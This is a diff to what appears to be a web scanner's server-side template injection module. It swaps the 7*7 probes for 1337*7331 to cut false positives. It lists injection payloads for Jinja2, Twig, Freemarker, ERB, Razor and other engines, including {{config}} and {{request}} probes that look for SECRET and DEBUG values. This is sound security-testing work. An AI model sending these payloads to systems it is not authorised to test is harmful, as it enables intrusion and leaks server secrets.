@@ -2,23 +2,25 @@
 SSTI (Server-Side Template Injection) bypass module.
 
 Injects arithmetic expressions that template engines evaluate. Looks for
-the computed result (e.g. 49 for 7*7) in the response body to confirm.
+the computed result in the response body to confirm. The product is high-entropy
+(1337*7331 = 9801547) because a short one such as 49 occurs naturally in large
+bodies (minified bundles, locale keys) and produced a baseline-identical false lead.
 
 Supported engine probes:
   Engine          Syntax          Result marker
   ─────────────── ─────────────── ─────────────
-  Jinja2 / Twig   {{7*7}}         49
+  Jinja2 / Twig   {{1337*7331}}         9801547
   Jinja2 (str)    {{7*'7'}}       7777777  (Jinja2) / 49 (Twig)
-  Freemarker      ${7*7}          49
-  JSP EL          ${7*7}          49  (same probe, different engine)
-  Velocity        #set($x=7*7)$x  49
-  ERB (Ruby)      <%= 7*7 %>      49
-  Slim / Pug      #{7*7}          49
-  Razor (.NET)    @(7*7)          49
-  Mako            ${7*7}          49
-  Smarty          {7*7}           49
-  Pebble          {{7*7}}         49
-  Groovy          ${7*7}          49
+  Freemarker      ${1337*7331}          9801547
+  JSP EL          ${1337*7331}          9801547  (same probe, different engine)
+  Velocity        #set($x=1337*7331)$x  9801547
+  ERB (Ruby)      <%= 1337*7331 %>      9801547
+  Slim / Pug      #{1337*7331}          9801547
+  Razor (.NET)    @(1337*7331)          9801547
+  Mako            ${1337*7331}          9801547
+  Smarty          {1337*7331}           9801547
+  Pebble          {{1337*7331}}         9801547
+  Groovy          ${1337*7331}          9801547
 
 Injection points:
   - All query parameters
@@ -49,16 +51,16 @@ except ImportError:
 
 # (category/engine, expression, expected_result_pattern)
 _PROBES: list[tuple[str, str, str]] = [
-    ("jinja2_twig",   "{{7*7}}",                    r"\b49\b"),
-    ("jinja2_str",    "{{7*'7'}}",                   r"7{7}|49"),   # 7777777 or 49
-    ("freemarker",    "${7*7}",                       r"\b49\b"),
-    ("velocity",      "#set($x=7*7)${x}",            r"\b49\b"),
-    ("erb_ruby",      "<%= 7*7 %>",                  r"\b49\b"),
-    ("slim_pug",      "#{7*7}",                      r"\b49\b"),
-    ("razor_dotnet",  "@(7*7)",                      r"\b49\b"),
-    ("smarty",        "{7*7}",                       r"\b49\b"),
-    ("generic_dollar","${7*7}",                      r"\b49\b"),
-    ("generic_at",    "@{7*7}",                      r"\b49\b"),
+    ("jinja2_twig",   "{{1337*7331}}",                r"\b9801547\b"),
+    ("jinja2_str",    "{{7*'7'}}",                   r"\b7{7}\b"),      # Jinja2 string repetition; Twig's 49 is left to the arithmetic probe
+    ("freemarker",    "${1337*7331}",                 r"\b9801547\b"),
+    ("velocity",      "#set($x=1337*7331)${x}",      r"\b9801547\b"),
+    ("erb_ruby",      "<%= 1337*7331 %>",            r"\b9801547\b"),
+    ("slim_pug",      "#{1337*7331}",                r"\b9801547\b"),
+    ("razor_dotnet",  "@(1337*7331)",                r"\b9801547\b"),
+    ("smarty",        "{1337*7331}",                 r"\b9801547\b"),
+    ("generic_dollar","${1337*7331}",                r"\b9801547\b"),
+    ("generic_at",    "@{1337*7331}",                r"\b9801547\b"),
     # Deeper probes — look for config/class objects (confirms Jinja2/Python)
     ("jinja2_config", "{{config}}",                  r"Config|SECRET|DEBUG|SQLALCHEMY"),
     ("jinja2_request","{{request}}",                 r"Request|environ|werkzeug|flask"),
@@ -80,18 +82,18 @@ class SSTIBypass:
         client: httpx.AsyncClient,
         limiter,
     ) -> bool:
-        """Quick check: inject {{7*7}} into first param, look for 49."""
+        """Quick check: inject {{1337*7331}} into first param, look for 9801547."""
         qs = parse_qs(urlparse(target).query)
         if not qs:
             return False
         param = next(iter(qs))
         sep = "&" if "?" in target else "?"
-        url = f"{target}{sep}{param}={{{{7*7}}}}"
+        url = f"{target}{sep}{param}={{{{1337*7331}}}}"
         try:
             async with limiter.http():
                 resp = await client.get(url)
                 limiter.adapt_to_response(resp)
-                return bool(re.search(r"\b49\b", resp.text))
+                return bool(re.search(r"\b9801547\b", resp.text))
         except httpx.RequestError:
             return False
 
